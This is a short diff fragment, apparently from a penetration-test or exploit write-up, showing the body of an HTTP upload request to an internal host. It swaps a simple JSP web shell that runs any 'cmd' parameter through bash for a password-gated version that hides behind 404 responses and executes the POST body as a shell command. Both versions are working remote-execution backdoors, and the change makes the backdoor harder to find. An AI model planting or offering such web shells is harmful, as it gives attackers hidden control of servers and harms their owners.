@@ -195,15 +195,20 @@ Host: 10.30.132.82:8081
 Content-Type: application/octet-stream
 Connection: close
 
-<%@ page import="java.io.*" %>
-<%
-String cmd = request.getParameter("cmd");
-if (cmd != null) {
-    Process p = Runtime.getRuntime().exec(new String[]{"/bin/bash", "-c", cmd});
-    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
-    String line;
-    while ((line = br.readLine()) != null) out.println(line);
-    br = new BufferedReader(new InputStreamReader(p.getErrorStream()));
-    while ((line = br.readLine()) != null) out.println(line);
-}
+<%@ page import="java.io.*,java.security.*" %><%
+if (!"POST".equals(request.getMethod())) { response.sendError(404); return; }
+String k = request.getReader().readLine();
+if (k == null || !k.contains(":")) { response.sendError(404); return; }
+String[] parts = k.split(":", 2);
+MessageDigest md = MessageDigest.getInstance("SHA-256");
+byte[] h = md.digest(parts[0].getBytes("UTF-8"));
+StringBuilder sb = new StringBuilder();
+for (byte b : h) sb.append(String.format("%02x", b));
+if (!"b55f5a4c6b1a97dbf0bfab29132ee1b2c71bbc89d8e3b06db82f2c831ea7e8a1".equals(sb.toString())) { response.sendError(404); return; }
+String c = parts[1];
+Process p = Runtime.getRuntime().exec(new String[]{"/bin/bash","-c",c});
+BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+String l; while ((l = br.readLine()) != null) out.println(l);
+br = new BufferedReader(new InputStreamReader(p.getErrorStream()));
+while ((l = br.readLine()) != null) out.println(l);
 %>
